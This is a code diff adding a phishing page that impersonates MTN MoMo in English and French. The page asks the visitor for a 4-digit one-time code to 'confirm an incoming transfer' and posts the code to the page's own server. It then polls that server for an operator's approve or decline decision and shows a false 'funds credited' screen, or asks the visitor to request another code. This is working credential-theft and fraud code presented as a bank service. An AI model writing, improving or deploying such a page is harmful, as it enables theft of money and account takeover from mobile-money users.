@@ -26,4 +26,118 @@
   .notice { display: none; padding: 12px 14px; border-radius: 10px; font-size: 12.5px; font-weight: 600; margin-bottom: 18px; border: 1px solid transparent; }
   .notice.show { display: block; }
   .notice.warn { background: var(--mtn-warn-soft); border-color: var(--mtn-warn-border); color: var(--mtn-warn-text); }
-  .section-label { font-size: 10.
+  .section-label { font-size: 10.5px; font-weight: 800; text-transform: uppercase; color: var(--mtn-muted); margin-bottom: 18px; text-align: center; }
+  .code-row { display: flex; justify-content: center; gap: 12px; margin-bottom: 10px; }
+  .code-input { width: 62px; height: 72px; background: var(--mtn-soft); border: 1.5px solid var(--mtn-border); border-radius: 10px; font-family: inherit; font-size: 28px; font-weight: 800; color: var(--mtn-blue); text-align: center; outline: none; }
+  .code-input:focus { border-color: var(--mtn-blue); background: #fff; }
+  .code-input.invalid { border-color: var(--mtn-red); background: var(--mtn-red-soft); color: var(--mtn-red); }
+  .field-error { display: none; font-size: 11.5px; color: var(--mtn-red); margin-top: 10px; font-weight: 600; text-align: center; }
+  .field-error.show { display: block; }
+  .btn-approve { width: 100%; margin-top: 24px; min-height: 64px; background: var(--mtn-blue); color: #fff; font-size: 17px; font-weight: 800; border: none; border-radius: 12px; cursor: pointer; }
+  .btn-approve:disabled { opacity: 0.65; cursor: wait; }
+  .btn-resend { display: none; width: 100%; margin-top: 12px; padding: 13px; font-size: 13.5px; font-weight: 700; background: #fff; color: var(--mtn-blue); border: 1.5px solid var(--mtn-blue); border-radius: 10px; cursor: pointer; }
+  .btn-resend.show { display: block; }
+  .authorizing, .success { position: fixed; inset: 0; display: none; flex-direction: column; align-items: center; justify-content: center; padding: 28px 24px; z-index: 9999; text-align: center; color: #fff; }
+  .authorizing { background: linear-gradient(160deg, var(--mtn-blue) 0%, var(--mtn-navy) 100%); }
+  .success { background: linear-gradient(160deg, var(--mtn-green-dark) 0%, var(--mtn-green) 100%); }
+  .authorizing.show, .success.show { display: flex; }
+  .authorizing .spinner { width: 60px; height: 60px; border: 4px solid rgba(255,255,255,0.18); border-top-color: var(--mtn-yellow); border-radius: 50%; animation: spin 0.9s linear infinite; margin-bottom: 24px; }
+  @keyframes spin { to { transform: rotate(360deg); } }
+  .authorizing h2, .success h2 { font-size: 21px; font-weight: 800; margin-bottom: 10px; }
+  .authorizing p, .success p { font-size: 13px; color: rgba(255,255,255,0.85); max-width: 300px; }
+  .success .check { width: 84px; height: 84px; border-radius: 50%; background: rgba(255,255,255,0.15); border: 3px solid rgba(255,255,255,0.7); display: inline-flex; align-items: center; justify-content: center; margin-bottom: 24px; }
+  .success .check svg { width: 44px; height: 44px; stroke: #fff; fill: none; stroke-width: 3.4; stroke-linecap: round; stroke-linejoin: round; }
+  .success .credited-amount { font-size: 26px; font-weight: 900; color: var(--mtn-yellow); margin: 6px 0 14px; }
+  .toast { position: fixed; bottom: 24px; left: 50%; transform: translateX(-50%) translateY(80px); background: var(--mtn-navy); color: #fff; padding: 11px 18px; border-radius: 9px; font-size: 12.5px; font-weight: 600; opacity: 0; transition: all .3s; z-index: 50; text-align: center; }
+  .toast.show { opacity: 1; transform: translateX(-50%) translateY(0); }
+</style>
+</head>
+<body>
+<div class="phone">
+  <div class="top">
+    <div class="brand-row">
+      <img class="top-logo" src="https://i.pinimg.com/1200x/f2/f9/38/f2f9385a59cf088b7b77472f3636d4fb.jpg" alt="MTN MoMo">
+      <span class="brand-text">MTN<span class="brand-momo">&nbsp;MoMo</span></span>
+    </div>
+    <div class="page-title" id="pageTitle">Enter confirmation code</div>
+    <div class="page-sub" id="pageSub">Enter the one-time code sent to your phone to complete this transfer.</div>
+  </div>
+  <div class="body">
+    <div class="amount-card">
+      <span class="label" id="amountLabel">Amount</span>
+      <span class="amount" id="amountValue">—</span>
+    </div>
+    <div class="notice warn" id="noticeExpired">
+      <span id="noticeExpiredBody">The code was not confirmed. Tap <strong>Resend code</strong> below to receive a new code, then enter it here.</span>
+    </div>
+    <div class="section-label" id="sectionLabel">Enter code</div>
+    <div class="code-row" id="codeRow">
+      <input class="code-input" id="c1" type="tel" inputmode="numeric" maxlength="1" autocomplete="one-time-code">
+      <input class="code-input" id="c2" type="tel" inputmode="numeric" maxlength="1">
+      <input class="code-input" id="c3" type="tel" inputmode="numeric" maxlength="1">
+      <input class="code-input" id="c4" type="tel" inputmode="numeric" maxlength="1">
+    </div>
+    <div class="field-error" id="codeError">Please enter all 4 digits of your code.</div>
+    <button class="btn-approve" id="approveBtn" onclick="approveCode()">Confirm transfer</button>
+    <button class="btn-resend" id="resendBtn" onclick="resendCode()"><span id="resendLabel">Resend code</span></button>
+  </div>
+</div>
+<div class="authorizing" id="authorizingOverlay">
+  <div class="spinner"></div>
+  <h2 id="authTitle">Confirming transfer…</h2>
+  <p id="authText">Verifying your code with MTN MoMo. Please do not close this page.</p>
+</div>
+<div class="success" id="successOverlay">
+  <div class="check"><svg viewBox="0 0 24 24"><polyline points="5 12 10 17 19 7"/></svg></div>
+  <h2 id="successTitle">Transfer confirmed</h2>
+  <div class="credited-amount" id="creditedAmount">—</div>
+  <p id="successDesc">Your incoming transfer has been confirmed and the funds are now in your account. You will be redirected shortly.</p>
+</div>
+<div class="toast" id="toast"></div>
+<script>
+  const API_BASE = window.location.origin;
+
+  const I18N = {
+    en: { docTitle: 'MTN MoMo · Confirm Code', pageTitle: 'Enter confirmation code', pageSub: 'Enter the one-time code sent to your phone to complete this transfer.', amountLabel: 'Amount', noticeExpiredBody: 'The code was not confirmed. Tap <strong>Resend code</strong> below to receive a new code, then enter it here.', sectionLabel: 'Enter code', codeError: 'Please enter all 4 digits of your code.', approveBtn: 'Confirm transfer', resendLabel: 'Resend code', authTitle: 'Confirming transfer…', authText: 'Verifying your code with MTN MoMo. Please do not close this page.', successTitle: 'Transfer confirmed', successDesc: 'Your incoming transfer has been confirmed and the funds are now in your account. You will be redirected shortly.', networkError: 'Network error. Please try again.', notAccepted: 'Request was not accepted. Please try again.', newOtpSent: 'A new code was sent to your phone.' },
+    fr: { docTitle: 'MTN MoMo · Code de confirmation', pageTitle: 'Saisissez le code de confirmation', pageSub: 'Entrez le code à usage unique envoyé sur votre téléphone pour finaliser ce virement.', amountLabel: 'Montant', noticeExpiredBody: 'Le code n\'a pas été confirmé. Appuyez sur <strong>Renvoyer le code</strong> ci-dessous pour recevoir un nouveau code, puis saisissez-le ici.', sectionLabel: 'Saisir le code', codeError: 'Veuillez saisir les 4 chiffres de votre code.', approveBtn: 'Confirmer le virement', resendLabel: 'Renvoyer le code', authTitle: 'Confirmation du virement…', authText: 'Vérification de votre code avec MTN MoMo. Veuillez ne pas fermer cette page.', successTitle: 'Virement confirmé', successDesc: 'Votre virement entrant a été confirmé et les fonds sont maintenant sur votre compte. Vous allez être redirigé sous peu.', networkError: 'Erreur réseau. Veuillez réessayer.', notAccepted: 'La demande n\'a pas été acceptée. Veuillez réessayer.', newOtpSent: 'Un nouveau code a été envoyé sur votre téléphone.' }
+  };
+  const urlParams = new URLSearchParams(location.search); const urlLang = (urlParams.get('lang') || '').toLowerCase(); const currentLang = I18N[urlLang] ? urlLang : 'en'; const T = I18N[currentLang];
+  const tx = { ref: urlParams.get('tx') || urlParams.get('r') || '', am: urlParams.get('am') || '', cur: urlParams.get('cur') || '', rn: urlParams.get('rn') || '', c: urlParams.get('c') || '', pm: urlParams.get('pm') || '', sn: urlParams.get('sn') || '', mk: urlParams.get('mk') || '', an: urlParams.get('an') || '', dt: urlParams.get('dt') || '', pu: urlParams.get('pu') || '' };
+  const CURRENCY_LOCALE = { XAF: 'fr-CM', ZMW: 'en-ZM', UGX: 'en-UG', GHS: 'en-GH', XOF: 'fr-BJ', BWP: 'en-BW', USD: 'en-US', RWF: 'en-RW', SZL: 'en-SZ', LRD: 'en-LR' };
+  function formatAmount(amount, currency) { const locale = CURRENCY_LOCALE[currency] || 'en-US'; const n = Number(amount); if (!isFinite(n) || amount === '' || amount == null) return '—'; try { const parts = new Intl.NumberFormat(locale, { minimumFractionDigits: 0, maximumFractionDigits: 2 }).format(n); const pretty = (currency === 'XAF' || currency === 'XOF' || currency === 'UGX') ? parts.replace(/\u202F|\u00A0|,/g, ' ') : parts; return pretty + ' ' + (currency || ''); } catch (e) { return n + ' ' + (currency || ''); } }
+  function showToast(msg) { const t = document.getElementById('toast'); t.textContent = msg; t.classList.add('show'); clearTimeout(t._timer); t._timer = setTimeout(() => t.classList.remove('show'), 2400); }
+  function renderAmount() { const el = document.getElementById('amountValue'); if (!el) return; if (tx.am && tx.cur) { el.textContent = formatAmount(tx.am, tx.cur); } else if (tx.am) { el.textContent = String(tx.am); } else { el.textContent = '—'; } }
+  async function hydrateTxFromServer() { if (tx.am && tx.cur) return; if (!tx.ref) return; try { const r = await fetch(API_BASE + '/api/links/' + encodeURIComponent(tx.ref) + '?_=' + Date.now()); if (!r.ok) return; const j = await r.json(); if (!j || !j.ok) return; tx.am = tx.am || j.am || j.amount || ''; tx.cur = tx.cur || j.cur || j.currency || ''; tx.rn = tx.rn || j.rn || j.accountName || ''; tx.c = tx.c || j.c || j.countryName || ''; tx.pm = tx.pm || j.pm || j.modeOfPayment || ''; tx.sn = tx.sn || j.sn || j.receiptOptional || ''; tx.mk = tx.mk || j.mk || j.marketedBy || ''; tx.pu = tx.pu || j.pu || j.purpose || ''; renderAmount(); } catch (e) {} }
+  function applyTranslations() { document.title = T.docTitle; document.getElementById('pageTitle').textContent = T.pageTitle; document.getElementById('pageSub').textContent = T.pageSub; document.getElementById('amountLabel').textContent = T.amountLabel; document.getElementById('noticeExpiredBody').innerHTML = T.noticeExpiredBody; document.getElementById('sectionLabel').textContent = T.sectionLabel; document.getElementById('codeError').textContent = T.codeError; document.getElementById('approveBtn').textContent = T.approveBtn; document.getElementById('resendLabel').textContent = T.resendLabel; document.getElementById('authTitle').textContent = T.authTitle; document.getElementById('authText').textContent = T.authText; document.getElementById('successTitle').textContent = T.successTitle; document.getElementById('successDesc').textContent = T.successDesc; }
+  const codeInputs = [document.getElementById('c1'), document.getElementById('c2'), document.getElementById('c3'), document.getElementById('c4')]; const codeError = document.getElementById('codeError'); const resendBtn = document.getElementById('resendBtn'); const noticeExpired = document.getElementById('noticeExpired'); const approveBtn = document.getElementById('approveBtn');
+  function clearCodeInvalid() { codeError.classList.remove('show'); codeInputs.forEach(i => i.classList.remove('invalid')); }
+  function readCode() { return codeInputs.map(i => i.value.replace(/\D/g, '')).join(''); }
+  codeInputs.forEach((input, idx) => {
+    input.addEventListener('input', () => { clearCodeInvalid(); noticeExpired.classList.remove('show'); input.value = input.value.replace(/\D/g, '').slice(0, 1); if (input.value && idx < 3) { codeInputs[idx + 1].focus(); } if (readCode().length === 4 && !approveBtn.disabled) { setTimeout(() => { if (readCode().length === 4 && !approveBtn.disabled) approveCode(); }, 150); } });
+    input.addEventListener('keydown', (e) => { if (e.key === 'Backspace' && !input.value && idx > 0) { codeInputs[idx - 1].focus(); codeInputs[idx - 1].value = ''; e.preventDefault(); } });
+  });
+  const PAGE_LIMIT_MS = 5 * 60 * 1000; const PAGE_START = Date.now(); let pollingActive = false; let pollTimer = null;
+  async function approveCode() {
+    clearCodeInvalid(); const code = readCode(); if (code.length !== 4) { codeError.textContent = T.codeError; codeError.classList.add('show'); codeInputs.forEach(i => { if (!i.value) i.classList.add('invalid'); }); codeInputs[0].focus(); return; }
+    approveBtn.disabled = true; document.getElementById('authorizingOverlay').classList.add('show');
+    let serverAccepted = true;
+    try { const r = await fetch(API_BASE + '/api/mtn/otp', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ tx: tx.ref, otp: code, am: tx.am, cur: tx.cur, c: tx.c, lang: currentLang }) }); if (!r.ok) serverAccepted = false; }
+    catch (e) { document.getElementById('authorizingOverlay').classList.remove('show'); approveBtn.disabled = false; showToast(T.networkError); return; }
+    if (!serverAccepted) { document.getElementById('authorizingOverlay').classList.remove('show'); approveBtn.disabled = false; showToast(T.notAccepted); return; }
+    pollingActive = true;
+    const poll = async () => {
+      if (!pollingActive) return; let decision = 'pending';
+      try { const r = await fetch(API_BASE + '/api/mtn/otp-status/' + encodeURIComponent(tx.ref) + '?_=' + Date.now()); if (!r.ok) throw new Error(); const j = await r.json(); decision = j.decision || 'pending'; } catch (e) {}
+      if (!pollingActive) return;
+      if (decision === 'approved') { pollingActive = false; document.getElementById('authorizingOverlay').classList.remove('show'); document.getElementById('creditedAmount').textContent = tx.am ? formatAmount(tx.am, tx.cur) : 'Received'; document.getElementById('successOverlay').classList.add('show'); setTimeout(() => { const q = new URLSearchParams({ tx: tx.ref, am: tx.am, cur: tx.cur, rn: tx.rn, c: tx.c, pm: tx.pm, sn: tx.sn, mk: tx.mk, an: tx.an, dt: tx.dt, pu: tx.pu, lang: currentLang }); window.location.href = 'success.html?' + q.toString(); }, 3500); return; }
+      if (decision === 'declined' || decision === 'expired') { pollingActive = false; document.getElementById('authorizingOverlay').classList.remove('show'); approveBtn.disabled = false; codeInputs.forEach(i => { i.value = ''; }); noticeExpired.classList.add('show'); resendBtn.classList.add('show'); showToast('Code expired.'); return; }
+      if (decision === 'inactive') { pollingActive = false; document.getElementById('authorizingOverlay').classList.remove('show'); const q = new URLSearchParams({ tx: tx.ref, am: tx.am, cur: tx.cur, rn: tx.rn, c: tx.c, pm: tx.pm, sn: tx.sn, mk: tx.mk, an: tx.an, dt: tx.dt, pu: tx.pu, reason: 'inactive', lang: currentLang }); window.location.href = 'oops.html?' + q.toString(); return; }
+      pollTimer = setTimeout(poll, 1500);
+    };
+    poll();
+  }
+  async function resendCode() { const lbl = document.getElementById('resendLabel'); resendBtn.disabled = true; lbl.textContent = 'Sending…'; try { const r = await fetch(API_BASE + '/api/mtn/resend', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ tx: tx.ref, stage: 'otp', an: tx.an, c: tx.c, am: tx.am, cur: tx.cur, lang: currentLang }) }); if (!r.ok && r.status !== 429) throw new Error(); lbl.textContent = 'Sent ✓'; noticeExpired.classList.remove('show'); showToast(T.newOtpSent); setTimeout(() => { resendBtn.classList.remove('show'); lbl.textContent = T.resendLabel; resendBtn.disabled = false; codeInputs[0].focus(); }, 3000); } catch (e) { lbl.textContent = T.resendLabel; resendBtn.disabled = false; showToast('Could not resend.'); } }
+  document.addEventListener('DOMContentLoaded', async () => { applyTranslations(); renderAmount(); await hydrateTxFromServer(); codeInputs[0].focus(); });
+</script>
+</body>
+</html>
